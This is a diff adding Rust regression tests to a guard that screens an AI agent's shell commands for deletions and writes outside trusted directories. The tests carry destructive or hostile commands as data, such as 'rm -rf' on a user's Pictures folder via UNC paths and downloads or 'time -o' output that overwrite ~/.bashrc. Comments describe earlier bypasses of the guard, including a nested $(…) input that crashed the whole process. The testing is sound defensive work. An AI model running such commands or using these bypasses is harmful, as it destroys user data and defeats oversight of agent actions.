@@ -309,6 +309,68 @@ mod tests {
         flagged(&d, "rm -rf $BUILD_DIR/x /c/Users/cd/Pictures", "outside_trusted_delete");
     }
 
+    /// P1-3 回归:`\\` 开头的 UNC / verbatim 路径是绝对路径,不当相对路径拼进信任目录。
+    /// 真实 git-bash 实测 `\\localhost\c$\x` → `/localhost/c$/x`(绝对);修复前全部静默 Allow。
+    #[test]
+    fn backslash_prefix_paths_are_absolute_not_trusted_relative() {
+        let d = load_embedded();
+        flagged(&d, r"rm -rf '\\localhost\c$\Users\cd\Pictures'", "outside_trusted_delete");
+        assert_eq!(observed(&d, r"echo x > '\\localhost\c$\TempAudit\probe.txt'"),
+            "/localhost/c$/tempaudit/probe.txt");
+        // verbatim 前缀剥掉后按盘符路径处理
+        assert_eq!(observed(&d, r"echo x > '\\?\C:\Users\cd\audit.txt'"), "/c/users/cd/audit.txt");
+        assert_eq!(observed(&d, r"echo x > '\\?\UNC\localhost\c$\t\a'"), "/localhost/c$/t/a");
+        // 控制组:正斜杠形态本来就正确
+        flagged(&d, "rm -rf //localhost/c$/Users/cd/Pictures", "outside_trusted_delete");
+    }
+
+    /// P1-6 回归:信任目录里单条坏条目(空串/非字符串)只跳过该条,规则 2/3 不再整体失效;
+    /// 条目全部失败时维持"证不出在外就不判"(fail-open,与 spec §4 一致)。
+    #[test]
+    fn single_bad_trusted_entry_does_not_disable_rules() {
+        let d = load_embedded();
+        let c = |resolved: serde_json::Value| Context::new(Box::leak(Box::new(serde_json::json!({
+            "v": 1, "permission_mode": "auto", "platform": "windows", "case_insensitive_paths": true,
+            "live_cwd": "/c/Users/cd/Documents/projects/SwitchLM", "home_dir": "/c/Users/cd",
+            "trusted_directories": {"additional": [],
+                "primary": {"path": "/c/Users/cd/Documents/projects/SwitchLM", "resolved": resolved }},
+        })))).raw;
+        // 一条空串混在好条目里:好条目照常生效,删除照常拦截(修复前:整组 None → Allow)
+        assert!(block_expl(judge_bash(&d, "rm -rf /c/Users/cd/Pictures",
+            c(serde_json::json!(["", "/c/Users/cd/Documents/projects/SwitchLM"])))).starts_with("[outside_trusted_delete] "));
+        // 信任目录内的删除不受坏条目影响(无假阳性)
+        assert_eq!(judge_bash(&d, "rm -rf ./target",
+            c(serde_json::json!(["", "/c/Users/cd/Documents/projects/SwitchLM"]))), Judgement::Allow);
+        // 条目全部失败:规则 2/3 跳过(fail-open 不变)
+        assert_eq!(judge_bash(&d, "rm -rf /c/Users/cd/Pictures", c(serde_json::json!([""]))), Judgement::Allow);
+    }
+
+    /// P1-4 回归:`curl -o` / `wget -O` 的显式落盘目标进入写入看护(修复前连 log 都没有)
+    #[test]
+    fn download_dest_is_watched() {
+        let d = load_embedded();
+        assert_eq!(observed(&d, "curl -o ~/.bashrc http://x"), "/c/users/cd/.bashrc");
+        assert_eq!(observed(&d, "wget -O ~/.bashrc http://x"), "/c/users/cd/.bashrc");
+        assert_eq!(observed(&d, "curl --output ~/.bashrc http://x"), "/c/users/cd/.bashrc");
+        assert_eq!(observed(&d, "wget --output-document ~/.bashrc http://x"), "/c/users/cd/.bashrc");
+        // 落在信任目录内 / stdout / 远程名落 cwd:不记
+        for c in ["curl -o out.txt http://x", "curl -o - http://x", "curl -O http://x", "wget -O- http://x"] {
+            pass(&d, c);
+        }
+    }
+
+    /// P1-5 回归:GNU time 的 `-o FILE` 计时输出文件进入写入看护(修复前被当包装选项值吃掉,Allow)。
+    /// 裸 `time` 是 bash 保留字不支持 -o(不写文件);`time` 作为词出现(路径调用/经包装命令)才真正写文件。
+    #[test]
+    fn time_output_file_is_watched() {
+        let d = load_embedded();
+        assert_eq!(observed(&d, "/usr/bin/time -o ~/.bashrc ls"), "/c/users/cd/.bashrc");
+        assert_eq!(observed(&d, "sudo time -o ~/.bashrc ls"), "/c/users/cd/.bashrc");
+        assert_eq!(observed(&d, "sudo time --output ~/.bashrc ls"), "/c/users/cd/.bashrc");
+        // 落在信任目录内 / 没有 -o / 裸 time 保留字:不记
+        for c in ["sudo time -o out.txt ls", "sudo time ls", "time -o ~/.bashrc ls"] { pass(&d, c); }
+    }
+
     /// P1-1 回归:双引号内 `$(…)` 的深括号曾绕过 paren_depth 护栏直达 brush 的递归下降
     /// (实测 ~1500 层起栈溢出 = 进程硬 abort,模型一条 tool_use 即可打死整个应用进程:
     /// 代理 + 托盘 + 看护器同进程陪葬)。期望 Unavailable("error") 转人工,绝不 abort。
